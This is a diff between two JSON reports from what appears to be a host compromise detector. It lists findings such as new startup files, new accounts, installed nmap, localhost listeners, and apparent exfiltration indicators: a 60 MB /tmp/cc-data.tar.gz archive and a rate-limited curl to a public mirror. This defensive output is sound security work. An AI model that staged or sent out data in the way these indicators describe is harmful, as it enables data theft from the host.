-    "summary": "/home/USER-3-0000/.config/hypr/hyprsunset.conf",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/hyprsunset.conf"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/hyprsunset.conf: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.548019+00:00 gid=1003 home=/home/USER-3-0000 inode=931154 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=8674c758b41d2308fd194e08b81957e89ce16ba1839087b9ce4eda5149026e3c size=364 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-60",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/input.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/input.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/input.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.547019+00:00 gid=1003 home=/home/USER-3-0000 inode=931150 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=b6e20aca9c3c4d34fa0fb40a0635ce3db5a3d388603eea55a5a4b487cff0df23 size=2920 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-61",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/looknfeel.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/looknfeel.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/looknfeel.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.548019+00:00 gid=1003 home=/home/USER-3-0000 inode=931155 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=e9a272c2c40ad7785011618c5ff8f5bdbb2bf75ba276655ab92f6a544d53da5a size=1468 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-62",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/monitors.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/monitors.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/monitors.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931148 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=b058b91a105fb8f04ba25648fffa7da9bc61cfa541c443eb3df2f55de2704f9f size=1973 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-63",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.config/hypr/xdph.conf",
-    "entities": [
-     "path:/home/USER-3-0000/.config/hypr/xdph.conf"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.config/hypr/xdph.conf: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.548019+00:00 gid=1003 home=/home/USER-3-0000 inode=931156 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=2fded88a27b89f33cbc2b64a1258117df74b591f39a84c78ec3504a7d3b09136 size=106 startup_dir=.config/hypr type=- uid=1003"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-64",
-   "check": "persistence.changes",
-   "variant": "startup",
-   "band": "medium",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.0347,
-   "suppressed_by": null,
-   "title": "A new startup file",
-   "from_host": {
-    "summary": "/home/USER-3-0000/.local/state/omarchy/toggles/hypr/flags.lua",
-    "entities": [
-     "path:/home/USER-3-0000/.local/state/omarchy/toggles/hypr/flags.lua"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup, since the baseline",
-      "text": "added: /home/USER-3-0000/.local/state/omarchy/toggles/hypr/flags.lua: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.495019+00:00 gid=1003 home=/home/USER-3-0000 inode=930616 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a6384f4531f68f2d06f5e0432bee92923e47d8aa22ad2078ef7add8e8a56b40b size=139 startup_dir=.local/state/omarchy/toggles/hypr type=- uid…"
-     }
-    ],
-    "uncertain": "earlier incomplete: walk of /etc/skel: 15 directories not entered; later incomplete: walk of /etc/skel: 15 directories not entered",
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-72",
    "check": "files.web",
    "variant": "secrets",
    "band": "medium",
@@ -2135,7 +1758,7 @@
     "excerpts": [
      {
       "where": "web_files",
-      "text": "/var/www/proof/.user.ini: ctime=2026-12-18T20:21:17.551263+00:00 gid=0 inode=826987 mode=0644 mtime=2026-12-18T20:21:17.551263+00:00 name_flags=['hidden'] nlink=1 place=/var/www setgid=False setuid=False size=56 type=- uid=0"
+      "text": "/var/www/proof/.user.ini: ctime=2026-12-20T17:11:47.464329+00:00 gid=0 inode=136674 mode=0644 mtime=2026-12-20T17:11:47.464329+00:00 name_flags=['hidden'] nlink=1 place=/var/www setgid=False setuid=False size=56 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -2144,7 +1767,7 @@
    }
   },
   {
-   "id": "F-74",
+   "id": "F-60",
    "check": "container.new",
    "variant": "new",
    "band": "low",
@@ -2172,7 +1795,7 @@
    }
   },
   {
-   "id": "F-75",
+   "id": "F-61",
    "check": "net.listener",
    "variant": null,
    "band": "low",
@@ -2201,7 +1824,94 @@
    }
   },
   {
-   "id": "F-79",
+   "id": "F-65",
+   "check": "net.peer",
+   "variant": "new_destination",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.4055,
+   "suppressed_by": null,
+   "title": "A new outgoing destination",
+   "from_host": {
+    "summary": "curl IP-2-0000/24 port 443 (open at collection)",
+    "entities": [
+     "program:curl",
+     "address:IP-2-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "peers, since the baseline",
+      "text": "added: curl IP-2-0000/24 port 443: program=curl"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-66",
+   "check": "net.transfer",
+   "variant": "archive",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.4055,
+   "suppressed_by": null,
+   "title": "A large archive in a scratch place",
+   "from_host": {
+    "summary": "/tmp/cc-data.tar.gz (60 MB)",
+    "entities": [
+     "path:/tmp/cc-data.tar.gz",
+     "account:USER-4-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "unusual_files",
+      "text": "/tmp/cc-data.tar.gz: ctime=2026-12-20T17:16:51.377043+00:00 gid=1004 inode=227 mode=0644 mtime=2026-12-20T17:16:51.377043+00:00 nlink=1 place=/tmp setgid=False setuid=False size=62914560 type=- uid=1004"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:16:51.377043+00:00",
+    "last_seen": "2026-12-20T17:16:51.377043+00:00"
+   }
+  },
+  {
+   "id": "F-67",
+   "check": "net.transfer",
+   "variant": "tool",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.4055,
+   "suppressed_by": null,
+   "title": "A transfer tool talking to a public address",
+   "from_host": {
+    "summary": "curl (pid 7782, USER-4-0000, /usr/bin/curl): connected to IP-3-0000 port 443, established",
+    "entities": [
+     "address:IP-3-0000",
+     "account:USER-4-0000",
+     "pid:7782",
+     "program:curl",
+     "exe:/usr/bin/curl"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "running process",
+      "text": "pid=7782 ppid=7777 comm=curl exe=/usr/bin/curl cmdline=curl -s --limit-rate 2k -o /dev/null https://mirrors.edge.kernel.org/pub/linux/kernel/v6.x/linux-6.8.tar.xz uids=[1004, 1004, 1004, 1004] start_time=2026-12-20T17:16:50.650000+00:00 cwd=/root"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:16:50.650000+00:00",
+    "last_seen": "2026-12-20T17:17:00.262786+00:00"
+   }
+  },
+  {
+   "id": "F-69",
    "check": "software.packages",
    "variant": "installed",
    "band": "low",
@@ -2220,49 +1930,20 @@
     "excerpts": [
      {
       "where": "packages, since the baseline",
-      "text": "added: lua54 x86_64: installed=1797625519 manager=pacman version=5.4.9-1"
+      "text": "added: lua54 x86_64: installed=1797786969 manager=pacman version=5.4.9-1"
      },
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap x86_64: installed=1797625519 manager=pacman version=7.993-2"
+      "text": "added: nmap x86_64: installed=1797786969 manager=pacman version=7.993-2"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:19+00:00",
-    "last_seen": "2026-12-18T20:25:19+00:00"
+    "first_seen": "2026-12-20T17:16:09+00:00",
+    "last_seen": "2026-12-20T17:16:09+00:00"
    }
   },
   {
-   "id": "F-76",
-   "check": "net.listener",
-   "variant": null,
-   "band": "low",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.231,
-   "suppressed_by": null,
-   "title": "A new listening port",
-   "from_host": {
-    "summary": "tcp 127.0.0.1:40121 netns=net:[4026531833]: containerd",
-    "entities": [
-     "program:containerd",
-     "address:127.0.0.1",
-     "account:root"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "listeners, since the baseline",
-      "text": "added: tcp 127.0.0.1:40121 netns=net:[4026531833]: programs=['containerd'] sockets=1 uids=[0]"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-77",
+   "id": "F-62",
    "check": "net.listener",
    "variant": null,
    "band": "low",
@@ -2291,7 +1972,7 @@
    }
   },
   {
-   "id": "F-78",
+   "id": "F-63",
    "check": "net.listener",
    "variant": null,
    "band": "low",
@@ -2320,13 +2001,42 @@
    }
   },
   {
-   "id": "F-73",
+   "id": "F-64",
+   "check": "net.listener",
+   "variant": null,
+   "band": "low",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.231,
+   "suppressed_by": null,
+   "title": "A new listening port",
+   "from_host": {
+    "summary": "tcp 127.0.0.1:45221 netns=net:[4026531833]: containerd",
+    "entities": [
+     "program:containerd",
+     "address:127.0.0.1",
+     "account:root"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "listeners, since the baseline",
+      "text": "added: tcp 127.0.0.1:45221 netns=net:[4026531833]: programs=['containerd'] sockets=1 uids=[0]"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-59",
    "check": "account.log_changes",
    "variant": "created",
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.1569,
+   "contribution": 0.0884,
    "suppressed_by": null,
    "title": "An account or group was changed (from the logs)",
    "from_host": {
@@ -2337,18 +2047,95 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:25:12",
+      "when": "2026-12-20T17:16:02",
       "where": "auth_journal",
       "text": "new user: name=www-data, UID=959, GID=958, home=/home/www-data, shell=/usr/sbin/nologin, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:25:12.938045+00:00",
-    "last_seen": "2026-12-18T20:25:12.938045+00:00"
+    "first_seen": "2026-12-20T17:16:02.326043+00:00",
+    "last_seen": "2026-12-20T17:16:02.326043+00:00"
    }
   },
   {
-   "id": "F-80",
+   "id": "F-68",
+   "check": "persistence.changes",
+   "variant": "skel_copy",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.0884,
+   "suppressed_by": null,
+   "title": "Start-up files copied from /etc/skel into new homes",
+   "from_host": {
+    "summary": "32 file(s) in /home/USER-3-0000, /home/USER-4-0000, each the same as /etc/skel's, which is as it was at the baseline: /home/USER-3-0000/.bash_logout, /home/USER-3-0000/.bash_profile, /home/USER-3-0000/.bashrc, /home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop, /home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop, /home/USER-3-0000/.config/autostart/print-applet.desktop and 26 more",
+    "entities": [
+     "path:/home/USER-3-0000/.bash_logout",
+     "path:/home/USER-3-0000/.bash_profile",
+     "path:/home/USER-3-0000/.bashrc",
+     "path:/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop",
+     "path:/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+     "path:/home/USER-3-0000/.config/autostart/print-applet.desktop",
+     "path:/home/USER-3-0000/.config/hypr/.luarc.json",
+     "path:/home/USER-3-0000/.config/hypr/autostart.lua",
+     "path:/home/USER-3-0000/.config/hypr/bindings.lua",
+     "path:/home/USER-3-0000/.config/hypr/hyprland.lua",
+     "path:/home/USER-3-0000/.config/hypr/hyprsunset.conf",
+     "path:/home/USER-3-0000/.config/hypr/input.lua",
+     "path:/home/USER-3-0000/.config/hypr/looknfeel.lua",
+     "path:/home/USER-3-0000/.config/hypr/monitors.lua",
+     "path:/home/USER-3-0000/.config/hypr/xdph.conf",
+     "path:/home/USER-3-0000/.local/state/omarchy/toggles/hypr/flags.lua",
+     "path:/home/USER-4-0000/.bash_logout",
+     "path:/home/USER-4-0000/.bash_profile",
+     "path:/home/USER-4-0000/.bashrc",
+     "path:/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop",
+     "path:/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+     "path:/home/USER-4-0000/.config/autostart/print-applet.desktop",
+     "path:/home/USER-4-0000/.config/hypr/.luarc.json",
+     "path:/home/USER-4-0000/.config/hypr/autostart.lua",
+     "path:/home/USER-4-0000/.config/hypr/bindings.lua",
+     "path:/home/USER-4-0000/.config/hypr/hyprland.lua",
+     "path:/home/USER-4-0000/.config/hypr/hyprsunset.conf",
+     "path:/home/USER-4-0000/.config/hypr/input.lua",
+     "path:/home/USER-4-0000/.config/hypr/looknfeel.lua",
+     "path:/home/USER-4-0000/.config/hypr/monitors.lua",
+     "path:/home/USER-4-0000/.config/hypr/xdph.conf",
+     "path:/home/USER-4-0000/.local/state/omarchy/toggles/hypr/flags.lua"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.bash_logout: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.629034+00:00 gid=1003 home=/home/USER-3-0000 inode=940377 mode=0644 mtime=2026-09-15T19:47:19+00:00 record=home_startup_file sha256=4330edf340394d0dae50afb04ac2a621f106fe67fb634ec81c4bfb98be2a1eb5 size=21 type=- uid=1003"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.bash_profile: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.654034+00:00 gid=1003 home=/home/USER-3-0000 inode=940495 mode=0644 mtime=2026-09-15T19:47:19+00:00 record=home_startup_file sha256=e149407c2bee17779caec70a7edd3d0000d172e7e4347429b80cb4d55bcec9c2 size=57 type=- uid=1003"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.bashrc: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.630034+00:00 gid=1003 home=/home/USER-3-0000 inode=940378 mode=0644 mtime=2026-12-20T17:09:42.802079+00:00 record=home_startup_file sha256=d78bd5405919c9c0d9aa5a3db47696286aa9c9d0a1c759785719054605da9a4b size=592 type=- uid=1003"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.648034+00:00 gid=1003 home=/home/USER-3-0000 inode=940469 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.649034+00:00 gid=1003 home=/home/USER-3-0000 inode=940470 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+     },
+     {
+      "text": "… and 27 more"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-70",
    "check": "process.injected",
    "variant": "replaced",
    "band": "low",
@@ -2358,26 +2145,26 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "dbus-broker-lau (pid 272): /usr/lib/libexpat.so.1.13.1 (deleted)",
+    "summary": "dbus-broker-lau (pid 279): /usr/lib/libexpat.so.1.13.1 (deleted)",
     "entities": [
      "program:dbus-broker-lau",
-     "pid:272",
+     "pid:279",
      "exe:/usr/bin/dbus-broker-launch"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=272 ppid=1 comm=dbus-broker-lau exe=/usr/bin/dbus-broker-launch cmdline=/usr/bin/dbus-broker-launch --scope system --audit uids=[81, 81, 81, 81] start_time=2026-12-18T20:18:42.320000+00:00 cwd=/"
+      "text": "pid=279 ppid=1 comm=dbus-broker-lau exe=/usr/bin/dbus-broker-launch cmdline=/usr/bin/dbus-broker-launch --scope system --audit uids=[81, 81, 81, 81] start_time=2026-12-20T17:08:25.760000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:42.320000+00:00",
-    "last_seen": "2026-12-18T20:18:42.320000+00:00"
+    "first_seen": "2026-12-20T17:08:25.760000+00:00",
+    "last_seen": "2026-12-20T17:08:25.760000+00:00"
    }
   },
   {
-   "id": "F-81",
+   "id": "F-71",
    "check": "process.injected",
    "variant": "replaced",
    "band": "low",
@@ -2397,16 +2184,16 @@
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=1 ppid=0 comm=systemd exe=/usr/lib/systemd/systemd cmdline=/usr/lib/systemd/systemd --switched-root --system --deserialize=55 uids=[0, 0, 0, 0] start_time=2026-12-18T20:18:36.110000+00:00 cwd=/"
+      "text": "pid=1 ppid=0 comm=systemd exe=/usr/lib/systemd/systemd cmdline=/usr/lib/systemd/systemd --switched-root --system --deserialize=56 uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:18.120000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:36.110000+00:00",
-    "last_seen": "2026-12-18T20:18:36.110000+00:00"
+    "first_seen": "2026-12-20T17:08:18.120000+00:00",
+    "last_seen": "2026-12-20T17:08:18.120000+00:00"
    }
   },
   {
-   "id": "F-82",
+   "id": "F-72",
    "check": "process.injected",
    "variant": "replaced",
    "band": "low",
@@ -2416,26 +2203,26 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-journal (pid 210): /usr/lib/libzstd.so.1.5.7 (deleted)",
+    "summary": "systemd-journal (pid 213): /usr/lib/libzstd.so.1.5.7 (deleted)",
     "entities": [
      "program:systemd-journal",
-     "pid:210",
+     "pid:213",
      "exe:/usr/lib/systemd/systemd-journald"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=210 ppid=1 comm=systemd-journal exe=/usr/lib/systemd/systemd-journald cmdline=/usr/lib/systemd/systemd-journald uids=[0, 0, 0, 0] start_time=2026-12-18T20:18:41.040000+00:00 cwd=/"
+      "text": "pid=213 ppid=1 comm=systemd-journal exe=/usr/lib/systemd/systemd-journald cmdline=/usr/lib/systemd/systemd-journald uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:23.330000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:41.040000+00:00",
-    "last_seen": "2026-12-18T20:18:41.040000+00:00"
+    "first_seen": "2026-12-20T17:08:23.330000+00:00",
+    "last_seen": "2026-12-20T17:08:23.330000+00:00"
    }
   },
   {
-   "id": "F-83",
+   "id": "F-73",
    "check": "process.injected",
    "variant": "replaced",
    "band": "low",
@@ -2445,26 +2232,26 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-network (pid 297): /usr/lib/libzstd.so.1.5.7 (deleted)",
+    "summary": "systemd-network (pid 300): /usr/lib/libzstd.so.1.5.7 (deleted)",
     "entities": [
      "program:systemd-network",
-     "pid:297",
+     "pid:300",
      "exe:/usr/lib/systemd/systemd-networkd"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=297 ppid=1 comm=systemd-network exe=/usr/lib/systemd/systemd-networkd cmdline=/usr/lib/systemd/systemd-networkd uids=[977, 977, 977, 977] start_time=2026-12-18T20:18:46.170000+00:00 cwd=/"
+      "text": "pid=300 ppid=1 comm=systemd-network exe=/usr/lib/systemd/systemd-networkd cmdline=/usr/lib/systemd/systemd-networkd uids=[977, 977, 977, 977] start_time=2026-12-20T17:09:00.620000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:46.170000+00:00",
-    "last_seen": "2026-12-18T20:18:46.170000+00:00"
+    "first_seen": "2026-12-20T17:09:00.620000+00:00",
+    "last_seen": "2026-12-20T17:09:00.620000+00:00"
    }
   },
   {
-   "id": "F-84",
+   "id": "F-74",
    "check": "process.injected",
    "variant": "replaced",
    "band": "low",
@@ -2474,26 +2261,26 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-udevd (pid 211): /usr/lib/libcrypto.so.4 (deleted), /usr/lib/libtss2-esys.so.0.0.1 (deleted), /usr/lib/libtss2-mu.so.0.0.1 (deleted), /usr/lib/libtss2-rc.so.0.0.0 (deleted), /usr/lib/libtss2-sys.so.1.0.1 (deleted)",
+    "summary": "systemd-udevd (pid 214): /usr/lib/libcrypto.so.4 (deleted), /usr/lib/libtss2-esys.so.0.0.1 (deleted), /usr/lib/libtss2-mu.so.0.0.1 (deleted), /usr/lib/libtss2-rc.so.0.0.0 (deleted), /usr/lib/libtss2-sys.so.1.0.1 (deleted)",
     "entities": [
      "program:systemd-udevd",
-     "pid:211",
+     "pid:214",
      "exe:/usr/bin/udevadm"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=211 ppid=1 comm=systemd-udevd exe=/usr/bin/udevadm cmdline=/usr/lib/systemd/systemd-udevd uids=[0, 0, 0, 0] start_time=2026-12-18T20:18:41.050000+00:00 cwd=/"
+      "text": "pid=214 ppid=1 comm=systemd-udevd exe=/usr/bin/udevadm cmdline=/usr/lib/systemd/systemd-udevd uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:23.340000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:18:41.050000+00:00",
-    "last_seen": "2026-12-18T20:18:41.050000+00:00"
+    "first_seen": "2026-12-20T17:08:23.340000+00:00",
+    "last_seen": "2026-12-20T17:08:23.340000+00:00"
    }
   },
   {
-   "id": "F-85",
+   "id": "F-75",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -2510,18 +2297,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:21:05",
+      "when": "2026-12-20T17:11:34",
       "where": "auth_journal",
       "text": "new group: name=compromise-checker, GID=959"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:21:05.745706+00:00",
-    "last_seen": "2026-12-18T20:21:05.745706+00:00"
+    "first_seen": "2026-12-20T17:11:34.782588+00:00",
+    "last_seen": "2026-12-20T17:11:34.782588+00:00"
    }
   },
   {
-   "id": "F-86",
+   "id": "F-76",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -2538,18 +2325,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:20:53",
+      "when": "2026-12-20T17:11:22",
       "where": "auth_journal",
       "text": "new user: name=USER-2-0000, UID=1000, GID=1000, home=/home/USER-2-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:20:53.358095+00:00",
-    "last_seen": "2026-12-18T20:20:53.358095+00:00"
+    "first_seen": "2026-12-20T17:11:22.003768+00:00",
+    "last_seen": "2026-12-20T17:11:22.003768+00:00"
    }
   },
   {
-   "id": "F-89",
+   "id": "F-79",
    "check": "package.changed",
    "variant": "lists",
    "band": "info",
@@ -2565,26 +2352,296 @@
     "excerpts": [
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1: ctime=2026-12-18T20:25:19.563973+00:00 gid=0 inode=826989 mode=0755 mtime=2026-12-18T20:25:19.563973+00:00 nlink=2 size=4096 type=d uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1: ctime=2026-12-20T17:16:09.138983+00:00 gid=0 inode=136679 mode=0755 mtime=2026-12-20T17:16:09.138983+00:00 nlink=2 size=4096 type=d uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/desc: ctime=2026-12-18T20:25:19.563973+00:00 gid=0 inode=827012 mode=0644 mtime=2026-12-18T20:25:19.563973+00:00 nlink=1 sha256=978e28abdb514adb535fe9dd09c0518e1c1b917717958e4abeefb8fe35baccc3 size=380 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/desc: ctime=2026-12-20T17:16:09.138983+00:00 gid=0 inode=136702 mode=0644 mtime=2026-12-20T17:16:09.138983+00:00 nlink=1 sha256=8caf456a01e42b2ad35f3813d9fad4b0bad681f3882b698bb72f524a7281077a size=380 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/files: ctime=2026-12-18T20:25:19.564004+00:00 gid=0 inode=827013 mode=0644 mtime=2026-12-18T20:25:19.564004+00:00 nlink=1 sha256=406e97f77e549b67092bb37feb0b0d3c72bde6e9cc13fafa892cf60e106b3f8a size=1101 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/files: ctime=2026-12-20T17:16:09.139015+00:00 gid=0 inode=136703 mode=0644 mtime=2026-12-20T17:16:09.139015+00:00 nlink=1 sha256=406e97f77e549b67092bb37feb0b0d3c72bde6e9cc13fafa892cf60e106b3f8a size=1101 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/mtree: ctime=2026-12-18T20:25:19.554026+00:00 gid=0 inode=826994 mode=0644 mtime=2026-08-25T16:47:47+00:00 nlink=1 sha256=5b881ea5e8c08f522aa878ec65e52c43bdceb0ec1d93ac29f8ff751743c76b08 size=1579 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/mtree: ctime=2026-12-20T17:16:09.127822+00:00 gid=0 inode=136684 mode=0644 mtime=2026-08-25T16:47:47+00:00 nlink=1 sha256=5b881ea5e8c08f522aa878ec65e52c43bdceb0ec1d93ac29f8ff751743c76b08 size=1579 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/nmap-7.993-2: ctime=2026-12-18T20:25:19.721141+00:00 gid=0 inode=827014 mode=0755 mtime=2026-12-18T20:25:19.721141+00:00 nlink=2 size=4096 type=d uid=0"
